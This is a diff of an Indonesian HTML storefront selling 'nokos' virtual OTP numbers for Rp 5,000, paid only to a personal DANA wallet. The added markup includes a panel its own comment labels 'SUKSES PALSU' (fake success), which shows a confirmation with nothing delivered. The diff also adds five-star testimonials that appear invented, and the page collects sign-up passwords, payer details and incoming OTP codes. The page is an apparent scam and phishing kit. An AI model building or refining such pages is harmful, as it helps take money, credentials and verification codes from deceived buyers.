@@ -6,294 +6,254 @@
 <title>denXrikachan — Nokos & Nomor Virtual OTP</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,Segoe UI,Roboto,sans-serif}
-body{
-  background: radial-gradient(circle at 50% 10%, #2a1065 0%, #12052b 45%, #060210 100%);
-  color:#fff; min-height:100vh; overflow-x:hidden; position:relative;
-}
-body::before{
-  content:""; position:fixed; inset:0; pointer-events:none; opacity:.55;
-  background-image:
-    radial-gradient(2px 2px at 20% 30%, #fff, transparent),
-    radial-gradient(1.5px 1.5px at 70% 20%, #d8b4fe, transparent),
-    radial-gradient(2px 2px at 80% 70%, #fff, transparent),
-    radial-gradient(1.5px 1.5px at 30% 80%, #a855f7, transparent),
-    radial-gradient(1px 1px at 50% 50%, #fff, transparent);
-  background-size: 300px 300px;
-}
+body{background:radial-gradient(circle at 50% 10%,#2a1065 0%,#12052b 45%,#060210 100%);color:#fff;min-height:100vh;overflow-x:hidden;position:relative}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;opacity:.6;z-index:0;background-image:radial-gradient(2px 2px at 20% 30%,#fff,transparent),radial-gradient(1.5px 1.5px at 70% 20%,#d8b4fe,transparent),radial-gradient(2px 2px at 80% 70%,#fff,transparent),radial-gradient(1.5px 1.5px at 30% 80%,#a855f7,transparent),radial-gradient(1px 1px at 50% 50%,#fff,transparent);background-size:300px 300px}
 .wrap{max-width:480px;margin:0 auto;padding:0 16px 60px;position:relative;z-index:2}
-header{
-  display:flex;align-items:center;justify-content:space-between;
-  padding:14px 0;border-bottom:1px solid rgba(255,255,255,.08);
-  position:sticky;top:0;background:rgba(18,5,43,.85);backdrop-filter:blur(10px);z-index:10;
-}
-.brand{display:flex;align-items:center;gap:8px;font-weight:800;font-size:15px;letter-spacing:.3px}
-.brand-logo{
-  width:32px;height:32px;border-radius:50%;
-  background:linear-gradient(135deg,#a855f7,#6b21a8);
-  display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:900;
-  box-shadow:0 0 12px rgba(168,85,247,.6);
-}
+header{display:flex;align-items:center;justify-content:space-between;padding:14px 0;border-bottom:1px solid rgba(255,255,255,.08);position:sticky;top:0;background:rgba(18,5,43,.85);backdrop-filter:blur(10px);z-index:10}
+.brand{display:flex;align-items:center;gap:8px;font-weight:800;font-size:15px}
+.brand-logo{width:32px;height:32px;border-radius:50%;background:linear-gradient(135deg,#a855f7,#6b21a8);display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:900;box-shadow:0 0 12px rgba(168,85,247,.6)}
 .live-dot{width:8px;height:8px;border-radius:50%;background:#22c55e;box-shadow:0 0 8px #22c55e;display:inline-block;margin-right:4px}
-.live-badge{
-  display:inline-flex;align-items:center;font-size:10px;font-weight:700;
-  background:rgba(34,197,94,.15);color:#4ade80;padding:4px 8px;border-radius:20px;border:1px solid rgba(34,197,94,.3);
-}
+.live-badge{display:inline-flex;align-items:center;font-size:10px;font-weight:700;background:rgba(34,197,94,.15);color:#4ade80;padding:4px 8px;border-radius:20px;border:1px solid rgba(34,197,94,.3)}
 .nav-btns{display:flex;gap:8px;align-items:center}
-.btn-masuk{
-  background:rgba(255,255,255,.08);color:#fff;border:1px solid rgba(255,255,255,.15);
-  padding:8px 12px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer;
-}
-.btn-daftar{
-  background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;
-  padding:8px 12px;border-radius:10px;font-size:11px;font-weight:700;
-  box-shadow:0 4px 14px rgba(168,85,247,.45);cursor:pointer;
-}
+.btn-masuk{background:rgba(255,255,255,.08);color:#fff;border:1px solid rgba(255,255,255,.15);padding:8px 12px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer}
+.btn-daftar{background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;padding:8px 12px;border-radius:10px;font-size:11px;font-weight:700;box-shadow:0 4px 14px rgba(168,85,247,.45);cursor:pointer}
 .hero{text-align:center;padding:26px 0 18px}
-.trust-pill{
-  display:inline-flex;align-items:center;gap:6px;
-  background:rgba(168,85,247,.14);border:1px solid rgba(168,85,247,.35);
-  color:#e9d5ff;font-size:10px;font-weight:600;padding:6px 12px;border-radius:30px;margin-bottom:16px;
-}
-h1{font-size:28px;line-height:1.2;font-weight:900;margin-bottom:12px;letter-spacing:-.5px}
-h1 .grad{
-  background:linear-gradient(90deg,#c084fc,#a855f7,#e879f9);
-  -webkit-background-clip:text;background-clip:text;color:transparent;
-}
+.trust-pill{display:inline-flex;align-items:center;gap:6px;background:rgba(168,85,247,.14);border:1px solid rgba(168,85,247,.35);color:#e9d5ff;font-size:10px;font-weight:600;padding:6px 12px;border-radius:30px;margin-bottom:16px}
+h1{font-size:28px;line-height:1.2;font-weight:900;margin-bottom:12px}
+h1 .grad{background:linear-gradient(90deg,#c084fc,#a855f7,#e879f9);-webkit-background-clip:text;background-clip:text;color:transparent}
 .hero p{font-size:12px;color:#cbd5e1;line-height:1.6;max-width:340px;margin:0 auto 14px}
 .hero p b{color:#fff}
 .tags{font-size:11px;color:#c084fc;font-weight:600;line-height:1.8;margin-bottom:18px}
 .cta-row{display:flex;gap:10px;justify-content:center;margin-bottom:16px}
-.cta-main{
-  flex:1;background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;
-  padding:13px;border-radius:14px;font-size:13px;font-weight:800;
-  box-shadow:0 8px 24px rgba(168,85,247,.5);cursor:pointer;
-}
-.cta-sub{
-  flex:1;background:rgba(255,255,255,.06);color:#fff;border:1px solid rgba(255,255,255,.18);
-  padding:13px;border-radius:14px;font-size:13px;font-weight:700;cursor:pointer;
-}
+.cta-main{flex:1;background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;padding:13px;border-radius:14px;font-size:13px;font-weight:800;box-shadow:0 8px 24px rgba(168,85,247,.5);cursor:pointer}
+.cta-sub{flex:1;background:rgba(255,255,255,.06);color:#fff;border:1px solid rgba(255,255,255,.18);padding:13px;border-radius:14px;font-size:13px;font-weight:700;cursor:pointer}
 .features{display:flex;justify-content:center;gap:12px;font-size:10px;color:#94a3b8;flex-wrap:wrap}
 .features span b{color:#e2e8f0}
 .stats{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:22px}
-.stat-card{
-  background:rgba(255,255,255,.04);border:1px solid rgba(168,85,247,.2);
-  border-radius:18px;padding:16px 10px;text-align:center;backdrop-filter:blur(6px);
-}
+.stat-card{background:rgba(255,255,255,.04);border:1px solid rgba(168,85,247,.2);border-radius:18px;padding:16px 10px;text-align:center}
 .stat-icon{font-size:24px;margin-bottom:6px}
-.stat-num{font-size:22px;font-weight:900;letter-spacing:-.5px}
+.stat-num{font-size:22px;font-weight:900}
 .stat-num.green{color:#4ade80}
 .stat-num.purple{color:#c084fc}
 .stat-num.yellow{color:#facc15}
 .stat-num.cyan{color:#22d3ee}
-.stat-label{font-size:9px;color:#94a3b8;font-weight:600;letter-spacing:.5px;margin-top:4px}
-
-.panel{
-  display:none; margin-top:24px; background:#18102e;
-  border:1px solid rgba(168,85,247,.35); border-radius:18px; padding:20px 16px;
-  box-shadow:0 12px 40px rgba(0,0,0,.6);
-}
-.panel.active{display:block; animation:fadeIn .3s ease}
+.stat-label{font-size:9px;color:#94a3b8;font-weight:600;margin-top:4px}
+.panel{display:none;margin-top:24px;background:#18102e;border:1px solid rgba(168,85,247,.35);border-radius:18px;padding:20px 16px;box-shadow:0 12px 40px rgba(0,0,0,.6)}
+.panel.active{display:block;animation:fadeIn .3s ease}
 @keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
 .panel h2{font-size:17px;margin-bottom:6px;text-align:center}
 .panel .sub{font-size:11px;color:#94a3b8;text-align:center;margin-bottom:16px}
 label{font-size:11px;color:#94a3b8;display:block;margin-bottom:4px}
-input{
-  width:100%;padding:12px;border:1px solid rgba(168,85,247,.3);border-radius:10px;
-  background:#0d0620;color:#fff;font-size:13px;margin-bottom:12px;outline:none;
-}
-input:focus{border-color:#a855f7;box-shadow:0 0 0 3px rgba(168,85,247,.2)}
-.btn-main{
-  width:100%;padding:13px;background:linear-gradient(135deg,#a855f7,#7e22ce);
-  color:#fff;border:0;border-radius:12px;font-size:13px;font-weight:800;cursor:pointer;
-  box-shadow:0 8px 20px rgba(168,85,247,.45);
-}
-.btn-main:active{opacity:.85}
+input{width:100%;padding:12px;border:1px solid rgba(168,85,247,.3);border-radius:10px;background:#0d0620;color:#fff;font-size:13px;margin-bottom:12px;outline:none}
+input:focus{border-color:#a855f7}
+.btn-main{width:100%;padding:13px;background:linear-gradient(135deg,#a855f7,#7e22ce);color:#fff;border:0;border-radius:12px;font-size:13px;font-weight:800;cursor:pointer;box-shadow:0 8px 20px rgba(168,85,247,.45)}
 .msg{text-align:center;font-size:11px;color:#f87171;margin-top:8px;min-height:14px}
-.country-title{font-size:12px;font-weight:800;color:#c084fc;margin:14px 0 8px;display:flex;align-items:center;gap:6px}
+.country-title{font-size:12px;font-weight:800;color:#c084fc;margin:14px 0 8px}
 .svc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:12px}
-.svc-btn{
-  background:rgba(255,255,255,.05);border:1px solid rgba(168,85,247,.25);
-  color:#e2e8f0;padding:9px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer;
-  text-align:left;
-}
+.svc-btn{background:rgba(255,255,255,.05);border:1px solid rgba(168,85,247,.25);color:#e2e8f0;padding:9px;border-radius:10px;font-size:11px;font-weight:600;cursor:pointer;text-align:left}
 .svc-btn.active{background:rgba(168,85,247,.3);border-color:#a855f7;color:#fff}
 .svc-btn small{display:block;color:#4ade80;font-weight:800;margin-top:3px}
-.dana-box{
-  background:rgba(17,142,250,.12);border:1px solid rgba(17,142,250,.5);
-  border-radius:14px;padding:16px;text-align:center;margin:12px 0;
-}
+.dana-box{background:rgba(17,142,250,.12);border:1px solid rgba(17,142,250,.5);border-radius:14px;padding:16px;text-align:center;margin:12px 0}
 .dana-title{font-size:13px;font-weight:800;color:#38bdf8;margin-bottom:6px}
 .dana-num{font-size:21px;font-weight:900;letter-spacing:1px;color:#fff;margin:6px 0}
 .dana-hint{font-size:11px;color:#94a3b8}
 .dana-amount{font-size:19px;font-weight:900;color:#4ade80;margin-top:8px}
 .otp-step{display:none;text-align:center;margin-top:16px}
 .otp-step.active{display:block}
-.otp-code{
-  font-size:26px;font-weight:900;letter-spacing:5px;color:#4ade80;
-  background:rgba(34,197,94,.1);border:1px dashed #22c55e;border-radius:12px;
-  padding:14px;margin:10px 0;
-}
+.otp-code{font-size:26px;font-weight:900;letter-spacing:5px;color:#4ade80;background:rgba(34,197,94,.1);border:1px dashed #22c55e;border-radius:12px;padding:14px;margin:10px 0}
 </style>
 </head>
 <body>
 <div class="wrap">
-
   <header>
-    <div class="brand">
-      <div class="brand-logo">d</div>
-      <span>denXrikachan</span>
-      <span class="live-badge"><span class="live-dot"></span>Live</span>
-    </div>
-    <div class="nav-btns">
-      <button class="btn-masuk" onclick="buka('loginBox')">Masuk</button>
-      <button class="btn-daftar" onclick="buka('regBox')">🚀 Daftar</button>
-    </div>
+    <div class="brand"><div class="brand-logo">d</div><span>denXrikachan</span><span class="live-badge"><span class="live-dot"></span>Live</span></div>
+    <div class="nav-btns"><button class="btn-masuk" onclick="buka('loginBox')">Masuk</button><button class="btn-daftar" onclick="buka('regBox')">🚀 Daftar</button></div>
   </header>
-
   <section class="hero">
     <div class="trust-pill">🚀 DIPERCAYA 4.512+ PENGGUNA DI INDONESIA</div>
     <h1>Beli Nokos &amp; Nomor Virtual OTP<br><span class="grad">Instan &amp; Terpercaya</span></h1>
     <p>Verifikasi akun lebih mudah dengan <b>nomor OTP dari berbagai negara</b>. Tersedia untuk <b>100+ aplikasi populer</b> ⚡</p>
     <div class="tags">Nokos WA · Nokos Shopee · Jasa OTP · Nokos Telegram · Nokos Indonesia</div>
-    <div class="cta-row">
-      <button class="cta-main" onclick="buka('regBox')">🚀 Gabung sekarang</button>
-      <button class="cta-sub" onclick="buka('orderBox')">Beli Nokos →</button>
-    </div>
-    <div class="features">
-      <span>🔒 <b>SSL Terenkripsi</b></span>
-      <span>⚡ <b>OTP 10–30 detik</b></span>
-      <span>💳 <b>DANA Only</b></span>
-    </div>
+    <div class="cta-row"><button class="cta-main" onclick="buka('regBox')">🚀 Gabung sekarang</button><button class="cta-sub" onclick="buka('orderBox')">Beli Nokos →</button></div>
+    <div class="features"><span>🔒 <b>SSL Terenkripsi</b></span><span>⚡ <b>OTP 10–30 detik</b></span><span>💳 <b>DANA Only</b></span></div>
     <div style="display:flex;justify-content:center;gap:8px;flex-wrap:wrap;margin-top:12px">
-  <div style="background:rgba(34,197,94,.12);border:1px solid rgba(34,197,94,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#4ade80;font-weight:700">
-    ✅ Garansi OTP 100%
-  </div>
-  <div style="background:rgba(56,189,248,.12);border:1px solid rgba(56,189,248,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#38bdf8;font-weight:700">
-    🔒 Server 24 Jam
-  </div>
-  <div style="background:rgba(250,204,21,.12);border:1px solid rgba(250,204,21,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#facc15;font-weight:700">
-    ⚡ Fast Respon CS
-  </div>
+      <div style="background:rgba(34,197,94,.12);border:1px solid rgba(34,197,94,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#4ade80;font-weight:700">✅ Garansi OTP 100%</div>
+      <div style="background:rgba(56,189,248,.12);border:1px solid rgba(56,189,248,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#38bdf8;font-weight:700">🔒 Server 24 Jam</div>
+      <div style="background:rgba(250,204,21,.12);border:1px solid rgba(250,204,21,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#facc15;font-weight:700">⚡ Fast Respon CS</div>
     </div>
   </section>
-
   <section class="stats">
     <div class="stat-card"><div class="stat-icon">📦</div><div class="stat-num green">1.248+</div><div class="stat-label">SUCCESS ORDER</div></div>
     <div class="stat-card"><div class="stat-icon">👥</div><div class="stat-num purple">4.512+</div><div class="stat-label">PENGGUNA TERDAFTAR</div></div>
     <div class="stat-card"><div class="stat-icon">🛒</div><div class="stat-num yellow">86+</div><div class="stat-label">LAYANAN TERSEDIA</div></div>
     <div class="stat-card"><div class="stat-icon">🌍</div><div class="stat-num cyan">12+</div><div class="stat-label">NEGARA</div></div>
   </section>
-
   <!-- DAFTAR -->
-  <div class="panel" id="regBox">
-    <h2>Daftar Akun Baru</h2>
-    <div class="sub">Wajib daftar pakai email sebelum order.</div>
-    <label>Email Kamu</label>
-    <input type="email" id="regEmail" placeholder="nama@email.com" autocomplete="off">
-    <label>Sandi</label>
-    <input type="password" id="regPass" placeholder="Buat sandi" autocomplete="off">
-    <label>Ulangi Sandi</label>
-    <input type="password" id="regPass2" placeholder="Ulangi sandi" autocomplete="off">
-    <button class="btn-main" onclick="prosesDaftar()">Daftar Sekarang</button>
-    <div class="msg" id="msgReg"></div>
-  </div>
-
-  <!-- LOGIN -->
-  <div class="panel" id="loginBox">
-    <h2>Masuk ke Akun</h2>
-    <div class="sub">Login dulu sebelum beli nokos.</div>
-    <label>Email</label>
-    <input type="email" id="loginEmail" placeholder="nama@email.com" autocomplete="off">
-    <label>Sandi</label>
-    <input type="password" id="loginPass" placeholder="Sandi kamu" autocomplete="off">
-    <button class="btn-main" onclick="prosesLogin()">Masuk</button>
-    <div class="msg" id="msgLogin"></div>
-  </div>
-
-  <!-- BELI -->
-  <div class="panel" id="orderBox">
-    <h2>Beli Nokos Premium</h2>
-    <div class="sub">Semua operator Rp 5.000 — bayar khusus DANA.</div>
-
-    <div class="country-title">🇮🇩 Indonesia</div>
-    <div class="svc-grid">
-      <button class="svc-btn active" onclick="pilihSvc(this,'Indonesia - Telkomsel')">Telkomsel <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - By.U')">By.U <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Tri (3)')">Tri (3) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Indosat')">Indosat <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - XL')">XL <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Smartfren')">Smartfren <small>Rp 5.000</small></button>
-    </div>
-
-    <div class="country-title">🌍 Luar Negeri</div>
-    <div class="svc-grid">
-      <button class="svc-btn" onclick="pilihSvc(this,'USA - T-Mobile')">USA (T-Mobile) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'USA - AT&T')">USA (AT&T) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Thailand - AIS')">Thailand (AIS) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Malaysia - Maxis')">Malaysia (Maxis) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - Docomo')">Jepang (Docomo) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - SoftBank')">Jepang (SoftBank) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Filipina - Globe')">Filipina (Globe) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Vietnam - Viettel')">Vietnam (Viettel) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Inggris - EE')">Inggris (EE) <small>Rp 5.000</small></button>
-      <button class="svc-btn" onclick="pilihSvc(this,'Singapura - Singtel')">Singapura (Singtel) <small>Rp 5.000</small></button>
-    </div>
-
-    <div id="formOrder">
-      <label>Email Tujuan (penerima OTP)</label>
-      <input type="email" id="emailOrder" placeholder="nama@email.com" autocomplete="off">
-      <button class="btn-main" onclick="lanjutBayar()">Lanjut ke Pembayaran</button>
-      <div class="msg" id="msgOrder"></div>
-    </div>
-
-    <div id="payStep" style="display:none">
-      <div class="dana-box">
-        <div class="dana-title">💙 PEMBAYARAN DANA ONLY</div>
-        <div class="dana-hint">Kirim tepat sesuai nominal ke nomor:</div>
-        <div class="dana-num">085794300625</div>
-        <div class="dana-hint">a.n. denXrikachan Store</div>
-        <div class="dana-amount">Rp 5.000</div>
-      </div>
-      <label>Nama Pengirim DANA</label>
-      <input type="text" id="danaName" placeholder="Nama sesuai akun DANA" autocomplete="off">
-      <label>Nomor DANA Pengirim</label>
-      <input type="tel" id="danaSender" placeholder="08xxxxxxxxxx" autocomplete="off">
-      <button class="btn-main" onclick="konfirmasiBayar()">Saya Sudah Bayar</button>
-      <div class="msg" id="msgPay"></div>
-    </div>
-
-    <div class="otp-step" id="otpStep">
-      <div style="font-size:12px;color:#94a3b8;margin-bottom:6px">Pembayaran diterima! Nomor Virtual Kamu:</div>
-      <div class="otp-code" id="nomorVirtual">+62 812-0000-0000</div>
-      <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan kode OTP yang kamu terima:</div>
-      <input type="text" id="otpInput" placeholder="6 digit OTP" maxlength="6" inputmode="numeric">
-      <button class="btn-main" onclick="verifikasiOtp()">Verifikasi OTP</button>
-      <div class="msg" id="msgOtp"></div>
-    </div>
-  </div>
-
+<div class="panel" id="regBox">
+  <h2>Daftar Akun Baru</h2>
+  <div class="sub">Wajib daftar pakai email sebelum order.</div>
+  <label>Email Kamu</label>
+  <input type="email" id="regEmail" placeholder="nama@email.com" autocomplete="off">
+  <label>Sandi</label>
+  <input type="password" id="regPass" placeholder="Buat sandi" autocomplete="off">
+  <label>Ulangi Sandi</label>
+  <input type="password" id="regPass2" placeholder="Ulangi sandi" autocomplete="off">
+  <button class="btn-main" onclick="prosesDaftar()">Daftar Sekarang</button>
+  <div class="msg" id="msgReg"></div>
 </div>
 
-<script>
+<!-- LOGIN -->
+<div class="panel" id="loginBox">
+  <h2>Masuk ke Akun</h2>
+  <div class="sub">Login dulu sebelum beli nokos.</div>
+  <label>Email</label>
+  <input type="email" id="loginEmail" placeholder="nama@email.com" autocomplete="off">
+  <label>Sandi</label>
+  <input type="password" id="loginPass" placeholder="Sandi kamu" autocomplete="off">
+  <button class="btn-main" onclick="prosesLogin()">Masuk</button>
+  <div class="msg" id="msgLogin"></div>
+</div>
+
+<!-- BELI -->
+<div class="panel" id="orderBox">
+  <h2>Beli Nokos Premium</h2>
+  <div class="sub">Semua operator Rp 5.000 — bayar khusus DANA.</div>
+
+  <div class="country-title">🇮🇩 Indonesia</div>
+  <div class="svc-grid">
+    <button class="svc-btn active" onclick="pilihSvc(this,'Indonesia - Telkomsel')">Telkomsel <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - By.U')">By.U <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Tri (3)')">Tri (3) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Indosat')">Indosat <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - XL')">XL <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Smartfren')">Smartfren <small>Rp 5.000</small></button>
+  </div>
+
+  <div class="country-title">🌍 Luar Negeri</div>
+  <div class="svc-grid">
+    <button class="svc-btn" onclick="pilihSvc(this,'USA - T-Mobile')">USA (T-Mobile) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'USA - AT&T')">USA (AT&T) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Thailand - AIS')">Thailand (AIS) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Malaysia - Maxis')">Malaysia (Maxis) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Jepang - Docomo')">Jepang (Docomo) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Jepang - SoftBank')">Jepang (SoftBank) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Filipina - Globe')">Filipina (Globe) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Vietnam - Viettel')">Vietnam (Viettel) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Inggris - EE')">Inggris (EE) <small>Rp 5.000</small></button>
+    <button class="svc-btn" onclick="pilihSvc(this,'Singapura - Singtel')">Singapura (Singtel) <small>Rp 5.000</small></button>
+  </div>
+
+  <div id="formOrder">
+    <label>Email Tujuan (penerima OTP)</label>
+    <input type="email" id="emailOrder" placeholder="nama@email.com" autocomplete="off">
+    <button class="btn-main" onclick="lanjutBayar()">Lanjut ke Pembayaran</button>
+    <div class="msg" id="msgOrder"></div>
+  </div>
+
+  <div id="payStep" style="display:none">
+    <div class="dana-box">
+      <div class="dana-title">💙 PEMBAYARAN DANA ONLY</div>
+      <div class="dana-hint">Kirim tepat sesuai nominal ke nomor:</div>
+      <div class="dana-num">085794300625</div>
+      <div class="dana-hint">a.n. denXrikachan Store</div>
+      <div class="dana-amount">Rp 5.000</div>
+    </div>
+    <label>Nama Pengirim DANA</label>
+    <input type="text" id="danaName" placeholder="Nama sesuai akun DANA" autocomplete="off">
+    <label>Nomor DANA Pengirim</label>
+    <input type="tel" id="danaSender" placeholder="08xxxxxxxxxx" autocomplete="off">
+    <button class="btn-main" onclick="konfirmasiBayar()">Saya Sudah Bayar</button>
+    <div class="msg" id="msgPay"></div>
+  </div>
+
+  <div class="otp-step" id="otpStep">
+    <div style="font-size:12px;color:#94a3b8;margin-bottom:6px">Pembayaran diterima! Nomor Virtual Kamu:</div>
+    <div class="otp-code" id="nomorVirtual">+62 812-0000-0000</div>
+    <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan kode OTP yang kamu terima:</div>
+    <input type="text" id="otpInput" placeholder="6 digit OTP" maxlength="6" inputmode="numeric">
+    <button class="btn-main" onclick="verifikasiOtp()">Verifikasi OTP</button>
+    <div class="msg" id="msgOtp"></div>
+  </div>
+</div>
+  <!-- SUKSES PALSU -->
+  <div class="panel" id="suksesPalsu">
+    <h2>✅ Verifikasi Berhasil!</h2>
+    <div class="sub">Terima kasih sudah order di denXrikachan.</div>
+    <div style="text-align:center;padding:16px 0">
+      <div style="font-size:40px">🎉</div>
+      <div style="font-size:13px;color:#e2e8f0;margin-top:8px">Nomor virtual kamu sedang diproses.</div>
+      <div style="font-size:11px;color:#94a3b8;margin-top:6px">Detail dikirim ke email/WhatsApp kamu dalam 1×24 jam.</div>
+      <button class="btn-main" style="margin-top:16px" onclick="location.reload()">Selesai</button>
+    </div>
+  </div>
+
+  <!-- TESTIMONI -->
+  <section style="margin-top:22px">
+    <div style="font-size:13px;font-weight:900;text-align:center;margin-bottom:10px">⭐ Apa Kata Mereka?</div>
+    <div style="display:flex;gap:8px;overflow-x:auto;padding-bottom:6px">
+      <div style="min-width:175px;background:#18102e;border:1px solid #a855f740;border-radius:12px;padding:10px">
+        <div style="display:flex;align-items:center;gap:6px;margin-bottom:6px"><div style="width:24px;height:24px;border-radius:50%;background:#a855f7;display:flex;align-items:center;justify-content:center;font-weight:900;font-size:11px">R</div><div><div style="font-weight:700;font-size:10px">Rizky_88</div><div style="font-size:8px;color:#facc15">★★★★★</div></div></div>
+        <div style="font-size:9px;color:#cbd5e1;line-height:1.4">"OTP Telkomsel masuk 10 detik langsung bisa verifikasi WA. Harga 5rb murah banget!"</div>
+      </div>
+      <div style="min-width:175px;background:#18102e;border:1px solid #a855f740;border-radius:12px;padding:10px">
+        <div style="display:flex;align-items:center;gap:6px;margin-bottom:6px"><div style="width:24px;height:24px;border-radius:50%;background:#22c55e;display:flex;align-items:center;justify-content:center;font-weight:900;font-size:11px">A</div><div><div style="font-weight:700;font-size:10px">Anisa_putri</div><div style="font-size:8px;color:#facc15">★★★★★</div></div></div>
+        <div style="font-size:9px;color:#cbd5e1;line-height:1.4">"Bayar DANA lancar, nomor Jepang langsung aktif buat verifikasi akun. Recommended!"</div>
+      </div>
+      <div style="min-width:175px;background:#18102e;border:1px solid #a855f740;border-radius:12px;padding:10px">
+        <div style="display:flex;align-items:center;gap:6px;margin-bottom:6px"><div style="width:24px;height:24px;border-radius:50%;background:#38bdf8;display:flex;align-items:center;justify-content:center;font-weight:900;font-size:11px">B</div><div><div style="font-weight:700;font-size:10px">Bagas_21</div><div style="font-size:8px;color:#facc15">★★★★★</div></div></div>
+        <div style="font-size:9px;color:#cbd5e1;line-height:1.4">"Udah 5x order di denXrikachan, OTP selalu masuk cepat. CS responsif!"</div>
+      </div>
+    </div>
+  </section>
+
+  <!-- FAQ -->
+  <section style="margin-top:22px">
+    <div style="font-size:13px;font-weight:900;text-align:center;margin-bottom:10px">❓ Pertanyaan Umum</div>
+    <div style="background:#18102e;border:1px solid #a855f740;border-radius:14px;overflow:hidden">
+      <details style="padding:12px;border-bottom:1px solid #ffffff10"><summary style="font-size:11px;font-weight:700;cursor:pointer">Berapa lama OTP masuk?</summary><p style="font-size:10px;color:#94a3b8;margin-top:6px">Rata-rata 10–30 detik setelah pembayaran terverifikasi.</p></details>
+      <details style="padding:12px;border-bottom:1px solid #ffffff10"><summary style="font-size:11px;font-weight:700;cursor:pointer">Apakah nomor bisa dipakai ulang?</summary><p style="font-size:10px;color:#94a3b8;margin-top:6px">Setiap order mendapat nomor fresh. Bisa reuse selama aktif.</p></details>
+      <details style="padding:12px;border-bottom:1px solid #ffffff10"><summary style="font-size:11px;font-weight:700;cursor:pointer">Metode pembayaran apa saja?</summary><p style="font-size:10px;color:#94a3b8;margin-top:6px">Khusus DANA ke 085794300625. Nominal tepat Rp 5.000.</p></details>
+      <details style="padding:12px"><summary style="font-size:11px;font-weight:700;cursor:pointer">Kalau OTP gagal masuk?</summary><p style="font-size:10px;color:#94a3b8;margin-top:6px">Hubungi CS via WhatsApp, garansi refund atau nomor pengganti.</p></details>
+    </div>
+  </section>
+
+  <!-- FOOTER -->
+  <footer style="text-align:center;margin-top:22px;padding:16px 0;border-top:1px solid #ffffff10">
+    <div style="font-size:10px;color:#94a3b8;margin-bottom:8px">Metode Pembayaran</div>
+    <div style="display:flex;justify-content:center;gap:8px;margin-bottom:10px">
+      <span style="background:#118efa30;border:1px solid #118efa;padding:4px 10px;border-radius:6px;font-size:10px;font-weight:700;color:#38bdf8">DANA</span>
+      <span style="background:#ffffff10;padding:4px 10px;border-radius:6px;font-size:10px;color:#64748b;text-decoration:line-through">QRIS</span>
+      <span style="background:#ffffff10;padding:4px 10px;border-radius:6px;font-size:10px;color:#64748b;text-decoration:line-through">BCA</span>
+    </div>
+    <div style="font-size:10px;color:#64748b">© 2026 denXrikachan · All Rights Reserved</div>
+    <div style="font-size:10px;color:#64748b;margin-top:4px">Syarat & Ketentuan · Kebijakan Privasi</div>
+  </footer>
+</div>
+
+<!-- TOMBOL WA MELAYANG -->
+<a href="https://wa.me/6285794300625?text=Halo%20CS%20denXrikachan" target="_blank" style="position:fixed;right:14px;bottom:80px;width:50px;height:50px;border-radius:50%;background:#25D366;display:flex;align-items:center;justify-content:center;box-shadow:0 8px 24px rgba(37,211,102,.5);z-index:9998;text-decoration:none">
